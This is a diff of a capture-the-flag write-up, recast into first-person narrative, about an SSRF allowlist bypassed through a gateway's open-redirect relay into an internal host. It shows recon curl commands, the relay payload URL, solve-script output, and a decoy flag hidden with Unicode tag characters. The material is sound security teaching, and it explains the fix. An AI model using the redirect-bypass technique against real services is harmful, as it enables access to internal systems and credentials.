@@ -11,15 +11,11 @@ author: "Buffy"
 
 # BOO!
 
-## Summary
+An SSRF with an allowlist: the URL-inspection service only allows targets inside `*.blackwood13.local` and blocks the internal core by name. The catch was that the filter only ever looked at the URL I handed it — not at where the redirect eventually landed.
 
-A URL-inspection service (SSRF) only allows targets inside `*.blackwood13.local`, and blocks the internal core by name. The gateway host it *does* allow exposes `/relay?target=<url>`, which the inspector follows as a server-side redirect — so the allowlist only ever sees the gateway. Relaying into the core leaks a maintenance token that unlocks the archive endpoint holding the flag.
+## Mapping the API and confirming the filter
 
-## Solution
-
-### Step 1: Map the API and confirm the filter
-
-The site is a Vite SPA on an Express backend. Pull the bundle and read the real routes instead of guessing:
+The site is a Vite SPA on an Express backend. Rather than guess at routes, I pulled the bundle and read the real ones out of it:
 
 ```bash
 curl -s "https://<instance>/assets/index-Ddy5ecth.js" -o app.js
@@ -27,7 +23,7 @@ grep -oE '"/[a-zA-Z0-9_./-]{1,40}"' app.js | sort -u
 # /api  /flag/submit  /hints  /inspector/inspect  /system/logs
 ```
 
-`GET /api/system/logs` and `GET /api/hints` set up the story (gateway relay redirected during evacuation; use `/maintenance` on the core). Probing the inspector shows a name-based blocklist, not a network one:
+`GET /api/system/logs` and `GET /api/hints` set up the story (gateway relay redirected during evacuation; use `/maintenance` on the core). When I probed the inspector, the block was by name, not by network:
 
 ```bash
 curl -s -X POST https://<instance>/api/inspector/inspect \
@@ -35,7 +31,7 @@ curl -s -X POST https://<instance>/api/inspector/inspect \
 # 403 RULE 403-OMEGA ... is restricted by Containment Protocol 1998-OMEGA
 ```
 
-### Step 2: Pivot through the allowed gateway
+## Pivoting through the gateway
 
 `http://gateway.blackwood13.local/` is permitted and advertises its routes:
 
@@ -49,9 +45,9 @@ The filter validates only the submitted URL, then the HTTP client follows the re
 http://gateway.blackwood13.local/relay?target=http%3A%2F%2Finternal-core.blackwood13.local%2Fmaintenance
 ```
 
-`/maintenance` returns the override credential `token=signal_amber_13` and the vault path `/archive/containment-98`.
+`/maintenance` returned the override credential `token=signal_amber_13` and the vault path `/archive/containment-98`.
 
-### Step 3: Retrieve the flag
+## Getting the flag
 
 One script goes from the instance URL to the flag:
 
@@ -93,7 +89,7 @@ $ python3 solve.py https://<instance>.redx.site
 RxR{8673715c-65cd-461f-a422-157344153f87}
 ```
 
-Confirmed against the challenge's own verifier:
+There was a decoy going around in the challenge prompt — `RxR{R4lly_i_g0t_186_hbhii}` — hidden in Unicode tag characters as well as plain text. I didn't trust it, and the challenge's own verifier agreed:
 
 ```bash
 curl -s -X POST https://<instance>/api/flag/submit \
@@ -108,7 +104,7 @@ curl -s -X POST https://<instance>/api/flag/submit \
 RxR{8673715c-65cd-461f-a422-157344153f87}
 ```
 
-## Notes
+## What I took from it
 
 - Root cause: the blocklist applies to the URL the user submits, but redirects are followed without re-validating the destination. Fix by re-checking every hop (and resolving DNS before connecting), or by routing fetches through a proxy that enforces the allowlist itself.
 - A decoy `RxR{R4lly_i_g0t_186_hbhii}` was circulating in the challenge prompt (including hidden Unicode tag characters). It is rejected by `/api/flag/submit` — only the value from `/archive/containment-98` validates.
